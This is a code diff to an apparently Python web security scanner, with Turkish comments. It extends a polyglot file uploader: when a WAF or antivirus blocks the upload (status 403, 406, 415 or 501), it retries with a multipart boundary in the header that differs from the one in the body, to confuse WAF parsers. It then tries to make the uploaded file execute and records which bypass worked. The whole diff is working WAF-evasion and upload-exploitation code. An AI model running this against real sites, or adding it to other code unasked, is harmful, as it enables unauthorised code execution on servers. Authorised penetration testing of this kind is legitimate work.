@@ -779,15 +779,29 @@ for _cmd in _IMAGETRAGICK_CMDS:
     })
 
 
-def _multipart_body(field: str, filename: str, mime: str, content: bytes) -> Tuple[bytes, str]:
-    boundary = "----WebKitFormBoundary" + "".join(random.choices(string.ascii_letters + string.digits, k=16))
+def _multipart_body(
+    field: str, filename: str, mime: str, content: bytes,
+    boundary: Optional[str] = None, header_param: Optional[str] = None,
+) -> Tuple[bytes, str]:
+    """Elle multipart gövde. ``header_param`` verilirse Content-Type'taki boundary
+    parametresi gövde ayracından FARKLI yazılır (WAF ayrıştırıcı atlatma —
+    bkz. MimeTypeConfuser.multipart_boundary_variants)."""
+    boundary = boundary or (
+        "----WebKitFormBoundary" + "".join(random.choices(string.ascii_letters + string.digits, k=16))
+    )
     body = (
         f"--{boundary}\r\n"
         f'Content-Disposition: form-data; name="{field}"; filename="{filename}"\r\n'
         f"Content-Type: {mime}\r\n"
         f"\r\n"
     ).encode() + content + f"\r\n--{boundary}--\r\n".encode()
-    return body, f"multipart/form-data; boundary={boundary}"
+    return body, f"multipart/form-data; {header_param or 'boundary=' + boundary}"
+
+
+# Yüklemenin içerik denetimi (WAF/AV) tarafından reddedildiğini gösteren durumlar.
+# 404/405 gibi "uç yok" yanıtları bilerek DAHİL DEĞİL — orada atlatılacak bir
+# denetim yoktur, boundary varyantı yalnız boşa istek olur.
+_UPLOAD_BLOCK_STATUSES = frozenset({403, 406, 415, 501})
 
 
 # ===========================================================================
@@ -832,15 +846,43 @@ class PolyglotFileUploader(BaseScanner):
                 logger.debug(f"[scanners.file_upload] {type(_fix_e).__name__}: {_fix_e!r}")
         return found or [(base, self._UPLOAD_FIELD_NAMES[0])]
 
+    def _post_multipart(self, url: str, body: bytes, ct: str):
+        return self.session.post(
+            url, data=body, headers={"Content-Type": ct},
+            timeout=15, allow_redirects=True,
+        )
+
+    def _boundary_bypass(self, url: str, field: str, payload: Dict, content: bytes):
+        """Yükleme engellendiyse multipart boundary varyantlarıyla yeniden dene.
+
+        Döner: ``(yanıt, header_param)`` — ilk ENGELLENMEYEN varyant; hiçbiri
+        geçmezse ``(None, None)``."""
+        from websecure.core.evasion import MimeTypeConfuser
+        base = "WebSecure" + "".join(random.choices(string.ascii_letters + string.digits, k=12))
+        for header_param, body_boundary in MimeTypeConfuser().multipart_boundary_variants(base):
+            body, ct = _multipart_body(
+                field, payload["filename"], payload["mime"], content,
+                boundary=body_boundary, header_param=header_param,
+            )
+            try:
+                resp = self._post_multipart(url, body, ct)
+            except Exception as exc:
+                _fu_logger.debug("[Polyglot] boundary %r: %s", header_param, exc)
+                continue
+            if resp.status_code not in _UPLOAD_BLOCK_STATUSES:
+                return resp, header_param
+        return None, None
+
     def _try_upload(self, url: str, field: str, payload: Dict) -> Optional[Dict]:
         content = payload["content_fn"]()
         body, ct = _multipart_body(field, payload["filename"], payload["mime"], content)
         try:
-            resp = self.session.post(
-                url, data=body,
-                headers={"Content-Type": ct},
-                timeout=15, allow_redirects=True,
-            )
+            resp = self._post_multipart(url, body, ct)
+            bypass_param = None
+            if resp.status_code in _UPLOAD_BLOCK_STATUSES:
+                _r, bypass_param = self._boundary_bypass(url, field, payload, content)
+                if _r is not None:
+                    resp = _r
             uploaded_url = self._extract_uploaded_url(resp, url)
             if resp.status_code in (200, 201) and uploaded_url:
                 # Try to trigger execution
@@ -853,6 +895,8 @@ class PolyglotFileUploader(BaseScanner):
                         f"Server stored at: {uploaded_url}. "
                         + (f"Execution confirmed: {exec_result}" if exec_result else
                            "Execution probe inconclusive.")
+                        + (f" Upload was blocked until the multipart boundary was sent as "
+                           f"'{bypass_param}' (WAF parser confusion)." if bypass_param else "")
                     ),
                     "evidence": {
                         "payload_type": payload["name"],
@@ -860,6 +904,7 @@ class PolyglotFileUploader(BaseScanner):
                         "mime": payload["mime"],
                         "upload_status": resp.status_code,
                         "uploaded_url": uploaded_url,
+                        "waf_bypass_boundary": bypass_param,
                         "execution_confirmed": bool(exec_result),
                         "execution_output": exec_result,
                     },
